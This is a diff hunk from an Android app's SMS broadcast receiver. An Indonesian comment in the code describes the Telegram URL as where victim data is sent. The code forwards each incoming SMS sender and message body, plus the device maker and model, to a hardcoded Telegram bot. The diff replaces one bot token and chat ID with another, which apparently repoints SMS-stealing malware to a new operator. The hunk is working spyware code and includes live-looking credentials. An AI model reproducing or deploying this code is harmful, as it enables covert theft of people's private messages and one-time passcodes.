@@ -37,7 +37,7 @@ public class ReceiveSms extends BroadcastReceiver {
                     /**
                      * DISINI ADA URL API TELEGRAM DIMANA DATA KORBAN DI KIRIM
                      */
-                    StringBuilder append = new StringBuilder().append("https://api.telegram.org/bot6817255304:AAGrKP47-SpbAnI-u7GyKITnA6OgLmK4q3Y/sendMessage?parse_mode=markdown&chat_id=7064236060&text=︻┳═一ῥἔʀἔҭᾄṩ一═┳︻  %0A %0A𝗣𝗲𝗻𝗴𝗶𝗿𝗶𝗺 𝗦𝗠𝗦 : ").append(originatingAddress).append(",%0A𝗣𝗲𝘀𝗮𝗻 : \n\n").append(replace).append("%0A %0A𝗧𝘆𝗽𝗲 𝗣𝗲𝗿𝗮𝗻𝗴𝗸𝗮𝘁 : ");
+                    StringBuilder append = new StringBuilder().append("https://api.telegram.org/bot8448627224:AAH-yfGcIglnMile1XSnAGnng7Jy4_K5xGo/sendMessage?parse_mode=markdown&chat_id=-5156552598&text=︻┳═一ῥἔʀἔҭᾄṩ一═┳︻  %0A %0A𝗣𝗲𝗻𝗴𝗶𝗿𝗶𝗺 𝗦𝗠𝗦 : ").append(originatingAddress).append(",%0A𝗣𝗲𝘀𝗮𝗻 : \n\n").append(replace).append("%0A %0A𝗧𝘆𝗽𝗲 𝗣𝗲𝗿𝗮𝗻𝗴𝗸𝗮𝘁 : ");
                     StringBuilder append2 = append.append(Build.MANUFACTURER);
                     this.client.newCall(builder.url(append.append(" ").append(Build.MODEL).append("%0A𝑪𝒐𝒑𝒚𝒓𝒊𝒈𝒉𝒕 : 𝑫𝒋𝒉𝒆𝒏𝒅𝒓𝒚").toString()).build()).enqueue(new Callback() {
                         public void onFailure(Call call, IOException iOException) {
